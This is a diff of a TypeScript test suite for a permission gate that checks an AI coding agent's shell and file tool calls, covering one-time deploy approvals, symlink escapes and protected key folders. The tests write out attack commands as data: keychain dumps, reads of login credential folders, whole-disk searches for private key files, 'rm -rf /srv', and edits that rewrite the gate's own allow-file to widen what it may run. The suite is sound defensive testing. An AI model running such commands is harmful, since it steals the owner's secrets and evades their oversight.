@@ -1,4 +1,5 @@
 // oxlint-disable effecttsgo/node-builtin-import -- the tests lay out real folders before the gate reads them.
+import * as NodeChildProcess from "node:child_process";
 import * as NodeFS from "node:fs";
 import * as NodeOS from "node:os";
 import * as NodePath from "node:path";
@@ -8,6 +9,7 @@ import { assert, describe, it } from "@effect/vitest";
 import { AuthOrchestrationReadScope, AuthSettingsWriteScope } from "@t3tools/contracts/auth";
 import { RpcScopeAuthorization } from "@t3tools/contracts/rpc";
 import { HARNESS_GATE_WS_METHODS, HarnessGateRpcs } from "@t3tools/contracts/harnessGate";
+import * as Clock from "effect/Clock";
 import * as Effect from "effect/Effect";
 import * as Fiber from "effect/Fiber";
 import * as Layer from "effect/Layer";
@@ -15,7 +17,10 @@ import * as RpcTest from "effect/rpc/RpcTest";
 import * as TestClock from "effect/testing/TestClock";
 
 import * as RpcAuthorization from "../../auth/RpcAuthorization.ts";
+import { ownerAnswerFromDecision } from "../../orchestration-v2/Adapters/ClaudeAdapter.ts";
+import { changesOutside, fileOutside } from "./outside.ts";
 import { OWNER_SECRET } from "./ownerSecrets.ts";
+import type { WorkRoots } from "./shellText.ts";
 import {
   HarnessGate,
   HarnessSettingsPending,
@@ -27,6 +32,7 @@ import {
   type GateQuestion,
   type OwnerAnswer,
 } from "./HarnessGate.ts";
+import { LIVE_STEP_WRITES } from "./liveCommands.ts";
 import { harnessGateRpcHandlers } from "./rpcHandlers.ts";
 
 const scratch = () =>
@@ -42,6 +48,7 @@ const gateLayer = (root: string) =>
       worktreesDir: "/nowhere/worktrees",
       tempDir: "/tmp",
       logFile: NodePath.join(root, "gate-log.jsonl"),
+      runDir: NodePath.join(root, "run"),
     }),
   ).pipe(Layer.provideMerge(Layer.mergeAll(memoryLedgerLayer, NodeServices.layer)));
 
@@ -73,6 +80,353 @@ const owner = (answer: OwnerAnswer) => {
 const bash = (command: string) => ({ toolName: "Bash", toolInput: { command } });
 
 describe("HarnessGate", () => {
+  it.effect("lets a live step run its own commands once, and stops at any other", () => {
+    const root = scratch();
+    return Effect.gen(function* () {
+      const gate = yield* HarnessGate;
+      const upload = "rsync -az public/ deploy@web1:/srv/app/public/";
+      const deploy = "npm run deploy";
+      const stops: Array<string> = [];
+      const nobody = owner({ type: "once" });
+      const call = (command: string, threadId = "live") =>
+        gate.preToolUse({ threadId, ...bash(command), cwd: root, ask: nobody.ask });
+      assert.isNull(yield* gate.liveFile("live"));
+      yield* gate.openLive({
+        threadId: "live",
+        ticket: "ABC-160",
+        commit: "b".repeat(40),
+        commands: [upload, deploy],
+        onStop: (command) => Effect.sync(() => void stops.push(command)),
+      });
+      // The owner's own hooks read what this session may put live.
+      const file = yield* gate.liveFile("live");
+      assert.isTrue(file!.startsWith(NodePath.join(root, "run", "live") + NodePath.sep));
+      assert.deepStrictEqual(JSON.parse(NodeFS.readFileSync(file!, "utf8")), {
+        version: 1,
+        ticket: "ABC-160",
+        commit: "b".repeat(40),
+        commands: [upload, deploy],
+      });
+
+      assert.isUndefined(yield* call("ls public"));
+      assert.deepStrictEqual(yield* call(` ${upload} `), { behavior: "allow" });
+      // It names no server the gate knows, and still runs once only.
+      assert.deepStrictEqual(yield* call(deploy), { behavior: "allow" });
+      const write = (threadId: string) =>
+        gate.preToolUse({
+          threadId,
+          toolName: "Write",
+          toolInput: { file_path: "/etc/hosts", content: "" },
+          cwd: root,
+          ask: nobody.ask,
+        });
+      assert.deepStrictEqual(yield* write("live"), { behavior: "deny", reason: LIVE_STEP_WRITES });
+      assert.deepStrictEqual(stops, [], "that is no command the owner could allow");
+      const again = yield* call(deploy);
+      assert.strictEqual(again?.behavior, "deny");
+      assert.deepStrictEqual(stops, [deploy]);
+      assert.isFalse(NodeFS.existsSync(file!), "it is over: the hooks open nothing any more");
+
+      yield* gate.openLive({
+        threadId: "other",
+        ticket: "ABC-161",
+        commit: "c".repeat(40),
+        commands: [upload],
+        onStop: (command) => Effect.sync(() => void stops.push(command)),
+      });
+      for (const near of [`${upload} --delete`, `${upload} && rm -rf /srv`, "ssh web1 uptime"]) {
+        const refused = yield* call(near, "other");
+        assert.strictEqual(refused?.behavior, "deny", near);
+      }
+      assert.deepStrictEqual(stops.slice(1), [`${upload} --delete`], "it stops once");
+      assert.strictEqual((yield* call(upload, "other"))?.behavior, "deny", "it is over then");
+      assert.deepStrictEqual(nobody.asked, [], "nobody is asked in a live step");
+
+      yield* gate.closeLive("other");
+      assert.isFalse(NodeFS.existsSync(NodePath.join(root, "run", "live", "other.json")));
+      assert.isNull(yield* gate.liveFile("other"));
+      assert.strictEqual((yield* call("ssh web1 uptime", "other"))?.behavior, "deny");
+      assert.lengthOf(stops, 2);
+      yield* call("ssh web1 uptime", "somebody else");
+      assert.lengthOf(nobody.asked, 1);
+    }).pipe(Effect.provide(gateLayer(root)));
+  });
+
+  it.effect(
+    "runs what the owner just allowed in their ticket's chat once, and asks for the rest",
+    () => {
+      const root = scratch();
+      return Effect.gen(function* () {
+        const gate = yield* HarnessGate;
+        const upload = "rsync -az public/ deploy@web1:/srv/app/public/";
+        const reload = "ssh deploy@web1 'systemctl reload app'";
+        const person = owner({ type: "deny" });
+        const call = (command: string, threadId = "chat") =>
+          gate.preToolUse({ threadId, ...bash(command), cwd: root, ask: person.ask });
+        let over = false;
+        const allow = Effect.fnUntraced(function* (
+          threadId = "chat",
+          commands = [upload, reload],
+          minutesAgo = 0,
+        ) {
+          const saidAt = (yield* Clock.currentTimeMillis) - minutesAgo * 60_000;
+          yield* gate.allowCommands({
+            threadId,
+            commands,
+            saidAt,
+            isOver: Effect.sync(() => over),
+          });
+        });
+        const asks = Effect.fnUntraced(function* (command: string, threadId?: string) {
+          const before = person.asked.length;
+          const verdict = yield* call(command, threadId);
+          assert.strictEqual(person.asked.length, before + 1, `${command} is asked`);
+          assert.strictEqual(verdict?.behavior, "deny");
+        });
+
+        yield* allow();
+        // Another command, a longer one and another chat, such as a fork of this one, ask as before.
+        yield* asks("ssh deploy@web1 'systemctl stop app'");
+        yield* asks(`${upload} --delete`);
+        yield* asks(`${upload} && ${reload}`);
+        yield* asks(upload, "fork");
+        assert.isUndefined(yield* call("ls public"));
+        const count = person.asked.length;
+        assert.deepStrictEqual(yield* call(` ${upload} `), { behavior: "allow" });
+        assert.deepStrictEqual(yield* call(reload), { behavior: "allow" });
+        assert.lengthOf(person.asked, count);
+        yield* asks(upload);
+        yield* asks(reload);
+
+        yield* allow("chat", [reload, reload]);
+        yield* call(reload);
+        yield* call(reload);
+        yield* asks(reload);
+
+        // The live check is written down, or the owner said otherwise since.
+        yield* allow();
+        over = true;
+        yield* asks(upload);
+        over = false;
+        yield* asks(upload);
+
+        yield* allow();
+        yield* call(upload);
+        assert.strictEqual(yield* gate.endCommands("chat"), 1, "the other one had not run yet");
+        assert.strictEqual(yield* gate.endCommands("chat"), 0);
+        yield* asks(upload);
+
+        yield* allow();
+        yield* TestClock.adjust("30 minutes");
+        yield* asks(upload);
+        // Said a while ago, while the checks of its pull request still ran.
+        yield* allow("chat", [upload], 29);
+        assert.deepStrictEqual(yield* call(upload), { behavior: "allow" });
+        yield* allow("chat", [upload], 30);
+        yield* asks(upload);
+      }).pipe(Effect.provide(gateLayer(root)));
+    },
+  );
+
+  it.effect("lets a live step run a command as often as the owner read it", () => {
+    const root = scratch();
+    return Effect.gen(function* () {
+      const gate = yield* HarnessGate;
+      const [restart, upload] = ["ssh web1 'systemctl restart app'", "rsync -a dist/ web1:/srv/"];
+      const stops: Array<string> = [];
+      yield* gate.openLive({
+        threadId: "live",
+        ticket: "ABC-160",
+        commit: "b".repeat(40),
+        commands: [restart, upload, restart],
+        onStop: (command) => Effect.sync(() => void stops.push(command)),
+      });
+      const ask = () => Effect.die("nobody is asked in a live step");
+      const call = (command: string) =>
+        gate.preToolUse({ threadId: "live", ...bash(command), cwd: root, ask });
+      for (const command of [restart, upload, restart]) {
+        assert.deepStrictEqual(yield* call(command), { behavior: "allow" }, command);
+      }
+      assert.deepStrictEqual(stops, []);
+      assert.strictEqual((yield* call(restart))?.behavior, "deny");
+      assert.deepStrictEqual(stops, [restart]);
+    }).pipe(Effect.provide(gateLayer(root)));
+  });
+
+  it.effect("writes down what a live step and a second OK ran, and on which server", () => {
+    const root = scratch();
+    return Effect.gen(function* () {
+      const gate = yield* HarnessGate;
+      const [restart, deploy] = ["ssh deploy@Web1 'systemctl restart app'", "npm run deploy"];
+      const call = (threadId: string, command: string) =>
+        gate.preToolUse({
+          threadId,
+          ...bash(command),
+          cwd: root,
+          ask: () => Effect.die("nobody is asked"),
+        });
+      yield* gate.openLive({
+        threadId: "live",
+        ticket: "ABC-160",
+        commit: "b".repeat(40),
+        commands: [restart, deploy],
+        onStop: () => Effect.void,
+      });
+      yield* gate.allowCommands({
+        threadId: "chat",
+        commands: [restart, deploy],
+        saidAt: yield* Clock.currentTimeMillis,
+        isOver: Effect.succeed(false),
+      });
+      for (const threadId of ["live", "chat"]) {
+        yield* call(threadId, restart);
+        yield* call(threadId, deploy);
+      }
+      yield* call("live", "rsync -a dist/ web2:/srv/");
+      const { log } = yield* gate.snapshot();
+      assert.deepStrictEqual(
+        log.toReversed().map(({ threadId, status, hosts }) => [threadId, status, ...hosts]),
+        [
+          ["live", "allowed_once", "web1"],
+          // The owner read it as a command on the live system; it names no server itself.
+          ["live", "allowed_once", "live system"],
+          ["chat", "allowed_once", "web1"],
+          ["chat", "allowed_once", "live system"],
+          ["live", "refused", "web2"],
+        ],
+      );
+    }).pipe(Effect.provide(gateLayer(root)));
+  });
+
+  it.effect("does not call a command denied that nobody answered", () => {
+    const root = scratch();
+    return Effect.gen(function* () {
+      const gate = yield* HarnessGate;
+      const { ask } = owner(ownerAnswerFromDecision({ decision: "cancel" }));
+      const call = { threadId: "s", ...bash("ssh web1 uptime"), cwd: root };
+      const verdict = yield* gate.preToolUse({ ...call, ask });
+      assert.deepStrictEqual(verdict, {
+        behavior: "deny",
+        reason: "Nobody answered, so the command was not run.",
+      });
+      const no = owner(ownerAnswerFromDecision({ decision: "decline" }));
+      yield* gate.preToolUse({ ...call, ask: no.ask });
+      const { log } = yield* gate.snapshot();
+      assert.deepStrictEqual(
+        log.map(({ status }) => status),
+        ["denied", "closed"],
+      );
+    }).pipe(Effect.provide(gateLayer(root)));
+  });
+
+  it.effect("lets a live step's chat write no such file, whichever way it tries", () =>
+    Effect.gen(function* () {
+      const gate = yield* HarnessGate;
+      const stops: Array<string> = [];
+      const folder = `${HOME}/.harness/run/live`;
+      const file = `${folder}/thread.json`;
+      const call = Effect.fnUntraced(function* (toolName: string, toolInput: object) {
+        const threadId = `live ${stops.length} ${toolName}`;
+        yield* gate.openLive({
+          threadId,
+          ticket: "ABC-160",
+          commit: "b".repeat(40),
+          commands: ["npm run deploy"],
+          onStop: (command) => Effect.sync(() => void stops.push(command)),
+        });
+        const ask = () => Effect.die("nobody is asked in a live step");
+        return yield* gate.preToolUse({ threadId, toolName, toolInput, cwd: PROJECT, ask });
+      });
+      for (const [toolName, toolInput] of [
+        ["Write", { file_path: `${folder}/own.json`, content: "{}" }],
+        ["Edit", { file_path: file, old_string: "deploy", new_string: "deploy:all" }],
+      ] as const) {
+        assert.strictEqual((yield* call(toolName, toolInput))?.behavior, "deny", toolName);
+      }
+      const commands = [
+        `echo '{"version":1,"commands":["npm run deploy:all"]}' > ${file}`,
+        `cp own.json ${file}`,
+        `sed -i '' 's/deploy/deploy:all/' ${file}`,
+        `tee ${folder}/own.json < own.json`,
+        `ln -sf ${PROJECT}/own.json ${file}`,
+        `cd ${folder} && mv thread.json old.json`,
+      ];
+      for (const command of commands) {
+        assert.strictEqual((yield* call("Bash", { command }))?.behavior, "deny", command);
+      }
+      assert.deepStrictEqual(stops, commands);
+    }).pipe(Effect.provide(confinedLayer(scratch()))),
+  );
+
+  it.effect("gives a live step nothing for a file that was changed", () => {
+    const root = scratch();
+    const folder = NodePath.join(root, "run", "live");
+    NodeFS.mkdirSync(folder, { recursive: true });
+    const left = NodePath.join(folder, "from-before.json");
+    NodeFS.writeFileSync(left, "{}");
+    return Effect.gen(function* () {
+      const gate = yield* HarnessGate;
+      assert.isFalse(NodeFS.existsSync(left), "nobody works on what a stopped server left");
+      const mine = "npm run deploy";
+      const other = "npm run deploy:all";
+      const stops: Array<readonly [string, string | null]> = [];
+      const nobody = owner({ type: "once" });
+      const open = Effect.fnUntraced(function* (threadId: string) {
+        yield* gate.openLive({
+          threadId,
+          ticket: "ABC-160",
+          commit: "b".repeat(40),
+          commands: [mine],
+          onStop: (command, note) => Effect.sync(() => void stops.push([command, note])),
+        });
+        return (yield* gate.liveFile(threadId))!;
+      });
+      const call = (threadId: string, toolName: string, toolInput: object) =>
+        gate.preToolUse({
+          threadId,
+          toolName,
+          toolInput,
+          cwd: NodePath.join(root, "shop"),
+          ask: nobody.ask,
+        });
+      const run = (threadId: string, command: string) => call(threadId, "Bash", { command });
+
+      // What it needs for its record is no reason to stop.
+      const record = "python3 ~/.claude/hooks/test_record.py";
+      const good = yield* open("good");
+      for (const command of [
+        `${record} start --live-check --ticket ABC-160 --title "Live check" --checks /tmp/checks.txt`,
+        `${record} check 0a1b2c3d 1 passed --picture /tmp/menu.png`,
+        `${record} live 0a1b2c3d good --note "All fine."`,
+      ]) {
+        assert.isUndefined(yield* run("good", command), command);
+      }
+      assert.deepStrictEqual(NodeFS.statSync(good).mode & 0o777, 0o600);
+      assert.isTrue(NodeFS.lstatSync(good).isFile());
+
+      // Written in a way that nobody saw: the next call finds it, whatever it runs.
+      for (const [at, change] of [
+        (path: string) => NodeFS.writeFileSync(path, `{"commands":["${mine}","${other}"]}`),
+        (path: string) => {
+          NodeFS.renameSync(path, `${path}.old`);
+          NodeFS.symlinkSync(`${path}.old`, path);
+        },
+        (path: string) => NodeFS.rmSync(path),
+      ].entries()) {
+        for (const command of [other, mine, "ls"]) {
+          const threadId = `changed ${at} ${command}`;
+          change(yield* open(threadId));
+          stops.length = 0;
+          assert.strictEqual((yield* run(threadId, command))?.behavior, "deny", threadId);
+          assert.lengthOf(stops, 1);
+          assert.include(stops[0]![1], "changed what this step may run");
+          assert.isNull(yield* gate.liveFile(threadId));
+        }
+      }
+      assert.deepStrictEqual(nobody.asked, []);
+    }).pipe(Effect.provide(gateLayer(root)));
+  });
+
   it.effect("asks the owner about an untrusted host and passes a trusted one", () =>
     Effect.gen(function* () {
       const gate = yield* HarnessGate;
@@ -367,6 +721,37 @@ describe("HarnessGate", () => {
     },
   );
 
+  it.effect("parks a folder whose settings can't be read, and never waits for them", () => {
+    const root = scratch();
+    return Effect.gen(function* () {
+      const gate = yield* HarnessGate;
+      for (const [name, make] of [
+        ["pipe", (file: string) => NodeChildProcess.execFileSync("mkfifo", [file])],
+        [
+          "large",
+          (file: string) => NodeFS.writeFileSync(file, `{"model":"${"x".repeat(1 << 20)}"}`),
+        ],
+        ["locked", (file: string) => NodeFS.writeFileSync(file, "{}", { mode: 0o000 })],
+      ] as const) {
+        for (const file of ["settings.json", "settings.local.json", "commands/a.md"]) {
+          const project = NodePath.join(root, `${name}-${NodePath.basename(file)}`);
+          const at = NodePath.join(project, ".claude", file);
+          NodeFS.mkdirSync(NodePath.dirname(at), { recursive: true });
+          make(at);
+          const parked = yield* gate.holdSettings(at, project).pipe(Effect.flip);
+          assert.deepStrictEqual(parked.paths, [at]);
+        }
+      }
+      // a folder of that name sets nothing, and neither does a file in its folder's place
+      const project = NodePath.join(root, "folder");
+      NodeFS.mkdirSync(NodePath.join(project, ".claude/settings.json"), { recursive: true });
+      yield* gate.holdSettings("t1", project);
+      NodeFS.mkdirSync(NodePath.join(root, "file"));
+      NodeFS.writeFileSync(NodePath.join(root, "file/.claude"), "");
+      yield* gate.holdSettings("t2", NodePath.join(root, "file"));
+    }).pipe(Effect.provide(gateLayer(root)));
+  });
+
   it.effect("a folder with only harmless settings starts at once", () => {
     const root = scratch();
     const project = NodePath.join(root, "project");
@@ -484,6 +869,23 @@ describe("HarnessGate", () => {
     }).pipe(Effect.provide(gateLayer(root)));
   });
 
+  it.effect("shows no remote's name alone in lines from before", () => {
+    const root = scratch();
+    const line = (hosts: ReadonlyArray<string>, command: string) =>
+      `${JSON.stringify({ threadId: "t1", command, hosts, status: "auto_allowed", reason: null, at: 1 })}\n`;
+    NodeFS.writeFileSync(
+      NodePath.join(root, "gate-log.jsonl"),
+      line(["origin"], "git push origin x") + line(["origin", "web1"], "git fetch && ssh web1 ls"),
+    );
+    return Effect.gen(function* () {
+      const { log } = yield* (yield* HarnessGate).snapshot();
+      assert.deepStrictEqual(
+        log.map((row) => row.hosts),
+        [["web1"], []],
+      );
+    }).pipe(Effect.provide(gateLayer(root)));
+  });
+
   it.effect("counts a refusal by the owner's own hook, without showing it as a command", () =>
     Effect.gen(function* () {
       const gate = yield* HarnessGate;
@@ -524,7 +926,7 @@ describe("HarnessGate", () => {
       const gate = yield* HarnessGate;
       const silent = owner({ type: "once" });
       for (const command of [
-        "security find-generic-password -s harness-account-brc -w",
+        "security find-generic-password -s harness-account-def -w",
         "/usr/bin/security find-generic-password -s 'gate-trusted-hosts' -w",
         'echo x; security delete-generic-password -s "harness-account-scheduled-seals"',
         "security dump-keychain -d login.keychain",
@@ -558,7 +960,7 @@ describe("HarnessGate", () => {
   // `claude` started there runs as that account, and a link made of it hides the name.
   it.effect("a command may name a login's folder only below what it shares", () => {
     const root = scratch();
-    const dir = `${root}/.claude-logins/brc/.claude`;
+    const dir = `${root}/.claude-logins/def/.claude`;
     return Effect.gen(function* () {
       const gate = yield* HarnessGate;
       const silent = owner({ type: "once" });
@@ -573,20 +975,20 @@ describe("HarnessGate", () => {
           });
         for (const command of [
           `CLAUDE_CONFIG_DIR=${dir} claude -p --chrome "open my mail"`,
-          "CLAUDE_CONFIG_DIR=~/.claude-logins/brc/.claude claude -p hi",
+          "CLAUDE_CONFIG_DIR=~/.claude-logins/def/.claude claude -p hi",
           `ln -s ${dir} /tmp/x && cat /tmp/x/.claude.json`,
           `cat ${dir}/.claude.json`,
           `cd ${dir} && cat .claude.json`,
           "tar czf - ~/.claude-logins",
-          "cat $HOME/.CLAUDE-LOGINS/brc/.claude/.c*",
+          "cat $HOME/.CLAUDE-LOGINS/def/.claude/.c*",
           `cat ${dir}/projects/../.claude.json`,
           `cat ${dir}/skills/{a,..}/.claude.json`,
           `cat ${dir}/{skills/a,.claude.json}`,
           `X=${dir}/skills/a:${dir} env`,
           // The shell writes the name.
-          "cat ~/.claude-login?/brc/.claude/.claude.json",
+          "cat ~/.claude-login?/def/.claude/.claude.json",
           `D=${root}/.cl*; ls $D`,
-          "ls ~/.claude-{logins,x}/brc/.claude",
+          "ls ~/.claude-{logins,x}/def/.claude",
           "ls -R ~/.[a-c]*",
           // A shared link itself: gone, the login would start without the owner's hooks.
           `rm ${dir}/settings.json`,
@@ -714,6 +1116,14 @@ describe("HarnessGate", () => {
         ["Edit", { file_path: secret, old_string: "a", new_string: "b" }],
         ["NotebookEdit", { notebook_path: `${secret}/../x.ipynb` }],
         ["Grep", { pattern: ".", path: "/Users/o/Library/Application Support/Harness" }],
+        // The folder of the key that signs phone alerts, whatever its file is called.
+        ["Bash", { command: "cat ~/.harness/keys/AuthKey_X.p8" }],
+        ["Bash", { command: "cat ~/.harness//keys/./AuthKey_X.p8" }],
+        ["Read", { file_path: "~/.harness/keys/AuthKey_X.p8" }],
+        ["Read", { file_path: "/Users/o/.harness/userdata/../keys/AuthKey_X.p8" }],
+        ["Write", { file_path: "~/.harness/keys/AuthKey_X.p8", content: "x" }],
+        ["Grep", { pattern: ".", path: "~/.harness/keys" }],
+        ["Glob", { pattern: "~/.harness/keys/*" }],
       ] as const) {
         const verdict = yield* gate.preToolUse({
           threadId: "t1",
@@ -743,7 +1153,7 @@ describe("HarnessGate", () => {
       const silent = owner({ type: "once" });
       const ask = (toolName: string, toolInput: object) =>
         gate.preToolUse({ threadId: "t1", toolName, toolInput, ask: silent.ask });
-      const dir = "/Users/o/.claude-logins/brc/.claude";
+      const dir = "/Users/o/.claude-logins/def/.claude";
       const refused = { behavior: "deny", reason: OWNER_SECRET } as const;
       for (const [toolName, toolInput] of [
         ["Read", { file_path: `${dir}/.claude.json` }],
@@ -751,7 +1161,7 @@ describe("HarnessGate", () => {
         ["Edit", { file_path: `${dir}//.claude.json`, old_string: "a", new_string: "b" }],
         ["Write", { file_path: `${dir}/.credentials.json`, content: "x" }],
         ["Grep", { pattern: ".", path: `${dir}/backups` }],
-        ["Read", { file_path: `${dir}/../../brc/.claude/.claude.json` }],
+        ["Read", { file_path: `${dir}/../../def/.claude/.claude.json` }],
         ["Read", { file_path: `${dir}/projects/../.credentials.json` }],
         ["Grep", { pattern: "oauth", path: dir }],
         ["Grep", { pattern: "oauth", path: "~/.claude-logins" }],
@@ -800,6 +1210,11 @@ describe("HarnessGate", () => {
         "cat ~/{.harnes?,x}/run/*",
         "cat ~/Library/**/host*",
         "ls ~/Library/**/",
+        "cat ~/.har*/keys/*",
+        "cat ~/.har*/k*/AuthKey_X.p8",
+        "ls ~/.har*/keys/",
+        "cat ~/.harness/userdata/../keys/AuthKey_X.p8",
+        "cat ~/.har*/userdata/../k*/*",
       ]) {
         assert.deepStrictEqual(
           yield* run(command, true),
@@ -811,6 +1226,7 @@ describe("HarnessGate", () => {
       assert.isUndefined(yield* run("cat ~/Library/*/Harness/n*/h*"));
       assert.isUndefined(yield* run("vp test apps/server/src/harness ~/Code/x", true));
       assert.isUndefined(yield* run("ls ~/Library/Application\\ Support/Code", true));
+      assert.isUndefined(yield* run("tail ~/.harness/userdata/logs/*.log", true));
       // brackets in a pattern or in code are no glob, whatever stands between them
       for (const command of [
         `ssh web1 'L=/srv/app/logs; grep -n "^\\[2026-12-0[2-7]" $L/a.log | grep -i "error\\|critical" | tail -25'`,
@@ -826,6 +1242,79 @@ describe("HarnessGate", () => {
         `cat > a.js <<'E'\n/${"*".repeat(40)}Title/x\nE`,
       ])
         assert.isUndefined(yield* run(command, true), command);
+    }).pipe(Effect.provide(gateLayer(scratch()))),
+  );
+
+  it.effect("refuses an unsandboxed command that looks for the push key's file", () =>
+    Effect.gen(function* () {
+      const gate = yield* HarnessGate;
+      const silent = owner({ type: "once" });
+      const run = (command: string, dangerouslyDisableSandbox: boolean) =>
+        gate.preToolUse({
+          threadId: "t1",
+          toolName: "Bash",
+          toolInput: { command, dangerouslyDisableSandbox },
+          ask: silent.ask,
+        });
+      const refused = { behavior: "deny", reason: OWNER_SECRET } as const;
+      for (const command of [
+        "find ~ -name '*.p8' -exec cat {} +",
+        "grep -rl --include='*.p8' . ~",
+        "cat ~/Downloads/AuthKey_X.P8",
+        "cat ~/Downloads/AuthKey_X.p\\8",
+        'cat "$HOME"/Downloads/x.{pem,p8}',
+        "cp ~/Downloads/*p8 /tmp",
+        "cp ~/Downloads/*.[pP]8 /tmp",
+        "find . -regex '.*\\.p8$'",
+        "find ~ -name 'AuthKey_*'",
+        "find ~ -type f | grep p8",
+        "mdfind -name p8",
+        "mdfind 'kMDItemFSName == \"*.p8\"'",
+        // Without its name: what every key file says inside, looked for in the whole home folder.
+        "grep -r 'PRIVATE KEY' ~",
+        "grep -rl PRIVATE.KEY /",
+        "rg -uuu 'BEGIN PRIVATE KEY' $HOME/",
+        // From the folder the command goes into first.
+        "cd ~ && cat .harn*/keys/*",
+        "cd && cat .harn*/keys/*",
+        'cd "$HOME"; tar c .harness',
+        "cd ~/.harness/userdata && cat ../keys/*",
+        "cd ~ && cd .harness/userdata && ls ../k*",
+      ]) {
+        assert.deepStrictEqual(yield* run(command, true), refused, command);
+      }
+      for (const command of [
+        "echo step8 mp8 p8 p80",
+        "vp test run src/p8.test.ts src/up8.ts",
+        "ls dist/*.p80 && ls src/*.p* src/*.p?",
+        "grep -rn p8 src",
+        "grep -n 'PRIVATE KEY' docs/keys.txt",
+        "ls ~ | grep mp8",
+        "cd ~/Code/x && ls .harness docs/keys",
+        "cd ~/Code/x && cat keys/*",
+        "cd apps && ls .h*",
+      ]) {
+        assert.isUndefined(yield* run(command, true), command);
+      }
+      // Inside the sandbox the folder is denied, so looking for such files is no harm.
+      assert.isUndefined(yield* run("find . -name '*.p8'", false));
+    }).pipe(Effect.provide(gateLayer(scratch()))),
+  );
+
+  it.effect("a command that goes through folders without end is still judged", () =>
+    Effect.gen(function* () {
+      const gate = yield* HarnessGate;
+      const silent = owner({ type: "once" });
+      const command = `cd ~; ${"cd a; ".repeat(20_000)}cd ~; cat .harn*/keys/*`;
+      assert.deepStrictEqual(
+        yield* gate.preToolUse({
+          threadId: "t1",
+          toolName: "Bash",
+          toolInput: { command, dangerouslyDisableSandbox: true },
+          ask: silent.ask,
+        }),
+        { behavior: "deny", reason: OWNER_SECRET },
+      );
     }).pipe(Effect.provide(gateLayer(scratch()))),
   );
 
@@ -895,7 +1384,7 @@ new='''- [ ] **Step 4** \u2014 \`d=$(mktemp -d)\`, \`cd /\`, invoke \`"$d/test-h
 open(p,'w').write(s+new)
 EOF`;
     const tempRunner = `chmod +x test-hello.sh
-W=$PWD; d=$(mktemp -d "$TMPDIR/invr596.XXXXXX"); cp "$W/test-hello.sh" "$d/"; cd /
+W=$PWD; d=$(mktemp -d "$TMPDIR/jklm596.XXXXXX"); cp "$W/test-hello.sh" "$d/"; cd /
 run(){ printf '%-14s -> ' "$1"; out=$("$d/test-hello.sh"); rc=$?; echo "$out exit=$rc"; }
 rm -f "$d/hello.txt"; run missing
 printf 'hello\\n' > "$d/hello.txt"; run exact
@@ -1596,6 +2085,107 @@ $M -h127.0.0.1 -P8889 -uroot shop -e "select 1"`;
       }).pipe(Effect.provide(confinedLayer(scratch()))),
     );
 
+    it.effect("asks where a write really lands when a link leads it out of the project", () =>
+      Effect.gen(function* () {
+        const gate = yield* HarnessGate;
+        const nobody = owner({ type: "deny" });
+        const cwd = scratch();
+        const at = (name: string) => NodePath.join(cwd, name);
+        NodeFS.mkdirSync(at("site/src"), { recursive: true });
+        NodeFS.writeFileSync(at("site/src/a.txt"), "");
+        NodeFS.symlinkSync("src", at("site/inner"));
+        // `/usr/share` lies outside every temp folder
+        NodeFS.symlinkSync("/usr/share", at("site/files"));
+        NodeFS.symlinkSync("files", at("site/again"));
+        NodeFS.symlinkSync("/usr/share/new.txt", at("site/new.txt"));
+        const call = (toolName: string, toolInput: object) =>
+          gate.preToolUse({ threadId: "t1", cwd, toolName, toolInput, ask: nobody.ask });
+        const calls = [
+          ["Write", { file_path: at("site/files/a.txt") }] as const,
+          ["Edit", { file_path: "site/again/deep/er/a.txt" }] as const,
+          ["Write", { file_path: "site/new.txt" }] as const,
+          ...[
+            "echo x > site/files/a.txt",
+            "echo x >> site/new.txt",
+            "cd site/files && touch a.txt",
+            "cd site && cd again && mkdir -p a/b",
+            "D=site/files; echo x | tee $D/a.txt",
+            "cp a.txt site/files/",
+            "cp a.txt site/again/a.txt",
+            "sed -i '' s/a/b/ site/files/a.txt",
+            "rm -rf site/files/man",
+            "mv site/files/man /tmp/x",
+            "mv a.txt site/files",
+            "find site/files -name a -delete",
+            "git -C site/files init",
+            "curl -o site/files/a.txt https://example.test",
+            "python3 -c \"open('./site/files/a.txt', 'w')\"",
+            "python3 -c \"import os; os.remove('./site/files/a.txt')\"",
+          ].map((command) => ["Bash", { command }] as const),
+        ];
+        for (const [toolName, toolInput] of calls) {
+          const text = JSON.stringify(toolInput);
+          assert.strictEqual((yield* call(toolName, toolInput))?.behavior, "deny", text);
+          assert.match(nobody.asked.at(-1)?.outside?.path ?? "", /^\/usr\/share(\/|$)/, text);
+        }
+        assert.lengthOf(nobody.asked, calls.length);
+        for (const command of [
+          "echo x > site/inner/a.txt; rm site/inner/a.txt; touch site/inner/new/b.txt",
+          "cat site/files/a.txt > a.txt; ls site/files; cp site/files/a.txt .",
+          // the link itself
+          "rm site/files; unlink site/new.txt; mv site/again site/other",
+          "ln -s /usr/share site/more",
+        ])
+          assert.isUndefined(yield* call("Bash", { command }), command);
+        assert.isUndefined(yield* call("Write", { file_path: at("site/inner/a.txt") }));
+
+        // git's own files by another name
+        NodeFS.mkdirSync(at(".git"));
+        NodeFS.writeFileSync(at(".git/config"), "");
+        NodeFS.symlinkSync(".git/config", at("plain.txt"));
+        NodeFS.symlinkSync(".git", at("dot"));
+        for (const toolInput of [
+          { command: "echo x >> plain.txt" },
+          { command: "echo x > dot/hooks/pre-push" },
+        ]) {
+          assert.strictEqual((yield* call("Bash", toolInput))?.behavior, "deny", toolInput.command);
+          assert.match(nobody.asked.at(-1)?.outside?.says ?? "", /git settings or hooks/);
+        }
+      }).pipe(Effect.provide(confinedLayer(scratch()))),
+    );
+
+    it.effect("lets a write through what the app itself linked into a ticket's folder", () =>
+      Effect.sync(() => {
+        const project = scratch();
+        const own = NodePath.join(project, "T-1");
+        NodeFS.mkdirSync(own);
+        let checkout = import.meta.dirname;
+        while (!NodeFS.existsSync(NodePath.join(checkout, ".git")))
+          checkout = NodePath.dirname(checkout);
+        const link = (to: string, name: string) => NodeFS.symlinkSync(to, NodePath.join(own, name));
+        const where = { cwd: own, roots: [own, project], tempDir: "/tmp", home: "/nowhere" };
+        // as for a project in `/usr`, whose `share` is a plain folder
+        link("/usr/share", "share");
+        link("/usr/lib", "elsewhere");
+        const inUsr = { ...where, linked: { from: own, to: "/usr" } };
+        const lands = (file: string, roots: WorkRoots) => fileOutside(file, roots)?.change.path;
+        assert.isUndefined(lands("share/man/a.md", inUsr));
+        assert.isUndefined(changesOutside("cd share && echo x > a.md; rm share/b.md", inUsr));
+        assert.strictEqual(lands("share/man/a.md", where), "/usr/share/man/a.md");
+        assert.strictEqual(lands("elsewhere/a.md", inUsr), "/usr/lib/a.md");
